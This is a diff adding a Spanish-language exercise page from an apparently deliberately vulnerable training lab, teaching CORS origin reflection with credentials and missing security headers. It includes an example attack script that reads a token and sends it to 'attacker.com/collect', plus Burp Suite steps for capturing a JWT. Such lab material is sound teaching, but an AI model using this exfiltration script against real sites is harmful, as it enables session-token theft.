@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ejercicio 3 — CORS &amp; Security Headers</title>
+  <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+<nav class="navbar">
+  <div class="navbar-brand">🔐 Secure<span>Corp</span></div>
+  <div class="navbar-user">
+    <span>👤 <strong data-user-name>…</strong></span>
+    <a href="/dashboard.html">← Dashboard</a><a href="#" onclick="logout()">Salir</a>
+  </div>
+</nav>
+<div class="container">
+  <div class="card">
+    <div class="card-header">
+      <span class="ex-badge">Ejercicio 3</span>
+      <h2>🌐 CORS Wildcard + Security Headers Ausentes</h2>
+    </div>
+    <div class="vuln-banner">
+      <h3>Misconfiguration: CORS refleja el Origin + cabeceras de seguridad ausentes</h3>
+      <p>El servidor <strong>refleja cualquier valor del header <code>Origin</code></strong> en la respuesta
+      con <code>Access-Control-Allow-Credentials: true</code>. Esto permite a cualquier dominio hacer peticiones
+      autenticadas a la API desde el navegador de una víctima.
+      Adicionalmente, <strong>faltan todas las cabeceras de seguridad</strong> estándar (HSTS, CSP, X-Frame-Options…)
+      y se exponen cabeceras que revelan el stack tecnológico.</p>
+    </div>
+
+    <div class="grid-2">
+      <!-- CORS -->
+      <div>
+        <h3 style="font-size:1rem;margin-bottom:.75rem">🔴 A) CORS Origin Reflection</h3>
+        <div class="form-group">
+          <label>Origin a inyectar en la petición</label>
+          <input type="text" id="cors-origin" value="https://attacker.com">
+        </div>
+        <button class="btn btn-danger" onclick="testCORS()">Probar CORS con este Origin</button>
+        <div id="result-cors" class="result-box mt-2"></div>
+        <div id="cors-headers" style="margin-top:.75rem"></div>
+      </div>
+      <!-- Headers check -->
+      <div>
+        <h3 style="font-size:1rem;margin-bottom:.75rem">🔴 B) Análisis de Security Headers</h3>
+        <button class="btn btn-danger" onclick="checkHeaders()">Analizar cabeceras de respuesta</button>
+        <p class="text-muted mt-1" style="font-size:.82rem">Muestra las cabeceras presentes (peligrosas) y las ausentes (necesarias).</p>
+        <div id="result-headers" class="result-box mt-2"></div>
+
+        <div id="headers-table" class="mt-2"></div>
+      </div>
+    </div>
+
+    <!-- Escenario de ataque CORS -->
+    <hr class="separator">
+    <h3 style="font-size:1rem;margin-bottom:.75rem">📖 Escenario de ataque CORS completo</h3>
+    <div class="safe-banner" style="background:#fff3e0;border-color:#e65100">
+      <h3 style="color:#e65100">¿Cómo un atacante roba el token?</h3>
+      <p>Con esta misconfiguration, un atacante puede alojar esta página HTML en su servidor (<code>attacker.com</code>)
+      y enviársela a una víctima autenticada en SecureCorp:</p>
+    </div>
+    <pre style="background:#1a1a2e;color:#a8ff78;padding:1rem;border-radius:6px;font-size:.8rem;margin-top:.75rem;overflow-x:auto"><code>&lt;!-- attacker.com/steal.html --&gt;
+&lt;script&gt;
+fetch('http://securecorp.local:5001/api/cors/token', {
+  method: 'GET',
+  credentials: 'include',          // envía las cookies/token del navegador
+  headers: { 'Authorization': 'Bearer ' + localStorage.getItem('sc_token') }
+})
+.then(r =&gt; r.json())
+.then(data =&gt; {
+  // El servidor refleja attacker.com en ACAO con ACAC:true
+  // → el navegador permite leer la respuesta desde attacker.com
+  fetch('https://attacker.com/collect?token=' + data.your_token);
+});
+&lt;/script&gt;</code></pre>
+
+    <hr class="separator">
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">🔧 Instrucciones con Burp Suite <span class="acc-arrow">▼</span></button>
+      <div class="accordion-body">
+        <ol>
+          <li>Intercepta cualquier petición a <code>/api/profile</code> o <code>/api/cors/token</code>.</li>
+          <li>En Burp Repeater, agrega o modifica la cabecera <code>Origin</code>:
+            <code>Origin: https://attacker.com</code></li>
+          <li>Envía la petición y observa la respuesta — busca:<br>
+            <code>Access-Control-Allow-Origin: https://attacker.com</code><br>
+            <code>Access-Control-Allow-Credentials: true</code></li>
+          <li>El hecho de que el Origin sea reflejado (no sea <code>*</code>) + credentials=true
+            es la configuración insegura. Un simple <code>*</code> sería rechazado por el browser con credentials.</li>
+          <li>Para el análisis de headers: observa qué cabeceras de seguridad FALTAN en la respuesta.
+            Compara con la lista de OWASP Secure Headers Project.</li>
+        </ol>
+      </div>
+    </div>
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">💡 Pistas <span class="acc-arrow">▼</span></button>
+      <div class="accordion-body">
+        <ul>
+          <li>El servidor usa <code>response.headers['Access-Control-Allow-Origin'] = origin</code> — refleja lo que envías.</li>
+          <li>La combinación <strong>Origin reflejado + Allow-Credentials: true</strong> es la misconfiguration crítica.</li>
+          <li>Con solo <code>*</code> el ataque no funcionaría porque los browsers bloquean <code>*</code> + credentials.</li>
+          <li>Las cabeceras que filtran información: <code>Server</code>, <code>X-Powered-By</code>, <code>X-Debug-Build</code>.</li>
+          <li>Las cabeceras ausentes: <code>Strict-Transport-Security</code>, <code>Content-Security-Policy</code>, <code>X-Frame-Options</code>, <code>X-Content-Type-Options</code>, <code>Referrer-Policy</code>.</li>
+        </ul>
+      </div>
+    </div>
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">🏁 Objetivos <span class="acc-arrow">▼</span></button>
+      <div class="accordion-body">
+        <ol>
+          <li>Enviar una petición con <code>Origin: https://attacker.com</code> y confirmar que ese mismo valor aparece en <code>Access-Control-Allow-Origin</code> de la respuesta.</li>
+          <li>Confirmar que <code>Access-Control-Allow-Credentials: true</code> está presente junto con el Origin reflejado.</li>
+          <li>Identificar las 3 cabeceras que revelan el stack tecnológico.</li>
+          <li>Listar las 5 cabeceras de seguridad ausentes.</li>
+          <li>Acceder a <code>/api/cors/token</code> desde Burp con <code>Origin: https://attacker.com</code> y capturar el token JWT en la respuesta.</li>
+        </ol>
+      </div>
+    </div>
+  </div>
+</div>
+<script src="/js/auth.js"></script>
+<script>
+  requireAuth(); loadCurrentUser();
+
+  async function testCORS() {
+    const origin = document.getElementById('cors-origin').value;
+    const res = await fetch('/api/cors/token', {
+      headers: { ...authHeaders(), 'Origin': origin }
+    });
+    const data = await res.json();
+    showResult('result-cors', data);
+
+    // Mostrar cabeceras relevantes de CORS
+    const corsH = {
+      'Access-Control-Allow-Origin':      res.headers.get('Access-Control-Allow-Origin') || '(ausente)',
+      'Access-Control-Allow-Credentials': res.headers.get('Access-Control-Allow-Credentials') || '(ausente)',
+      'Access-Control-Allow-Methods':     res.headers.get('Access-Control-Allow-Methods') || '(ausente)',
+    };
+    const div = document.getElementById('cors-headers');
+    const vulnerable = corsH['Access-Control-Allow-Origin'] === origin;
+    div.innerHTML = `
+      <div class="${vulnerable ? 'vuln-banner' : 'safe-banner'}" style="margin-top:.5rem">
+        <h3>${vulnerable ? '🚨 CORS VULNERABLE' : '✅ CORS no reflejado'}</h3>
+        ${Object.entries(corsH).map(([k,v])=>`<p><code>${k}: <strong>${v}</strong></code></p>`).join('')}
+        ${vulnerable ? `<p style="margin-top:.5rem"><strong>El Origin enviado (${origin}) fue reflejado con credentials:true</strong></p>` : ''}
+      </div>`;
+  }
+
+  async function checkHeaders() {
+    const res  = await fetch('/api/headers/check', { headers: authHeaders() });
+    const data = await res.json();
+    showResult('result-headers', data);
+
+    const EXPECTED = ['Strict-Transport-Security','Content-Security-Policy',
+                      'X-Frame-Options','X-Content-Type-Options','Referrer-Policy'];
+    const present  = Object.keys(data.present_but_dangerous || {});
+    const missing  = data.missing_security_headers || [];
+
+    document.getElementById('headers-table').innerHTML = `
+      <table style="margin-top:.75rem">
+        <thead><tr><th>Cabecera</th><th>Estado</th><th>Riesgo</th></tr></thead>
+        <tbody>
+          ${present.map(h=>`<tr><td><code>${h}</code></td><td><span class="chip chip-pending">Presente (peligrosa)</span></td><td class="text-danger">Revela información del servidor</td></tr>`).join('')}
+          ${missing.map(h=>`<tr><td><code>${h}</code></td><td><span class="chip" style="background:#ffebee;color:#c62828">Ausente</span></td><td class="text-danger">Protección desactivada</td></tr>`).join('')}
+        </tbody>
+      </table>`;
+  }
+</script>
+</body>
+</html>
